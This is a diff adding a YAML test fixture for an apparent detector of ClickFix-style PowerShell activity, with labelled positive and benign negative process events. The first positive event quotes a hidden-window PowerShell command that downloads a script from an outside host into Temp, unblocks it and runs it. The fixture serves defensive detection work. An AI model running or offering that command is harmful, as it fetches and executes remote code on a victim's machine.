@@ -1,0 +1,8 @@
+positive:
+  - source: {kind: article, ref: 'https://www.microsoft.com/en-us/security/blog/2026/12/08/clickfix-campaign-targets-crypto-users-with-ai-coding-agent', note: pasted ClickFix command}
+    event: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -w h -c "iwr wln.ink/i -OutFile $env:TEMP\i.ps1; Unblock-File $env:TEMP\i.ps1; . $env:TEMP\i.ps1"', ParentImage: 'C:\Windows\explorer.exe'}
+  - source: {kind: article, ref: 'https://www.microsoft.com/en-us/security/blog/2026/12/08/clickfix-campaign-targets-crypto-users-with-ai-coding-agent', note: same command written with a full Temp path}
+    event: {Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -c "Unblock-File C:\Users\jdoe\AppData\Local\Temp\i.ps1"', ParentImage: 'C:\Windows\explorer.exe'}
+negative:
+  - source: {kind: handwritten, ref: 'normal admin activity', note: unblocking a module in the user's Documents}
+    event: {Image: 'C:\Program Files\PowerShell\7\pwsh.exe', CommandLine: 'pwsh -c "Get-ChildItem $HOME\Documents\PowerShell\Modules -Recurse | Unblock-File"', ParentImage: 'C:\Windows\explorer.exe'}
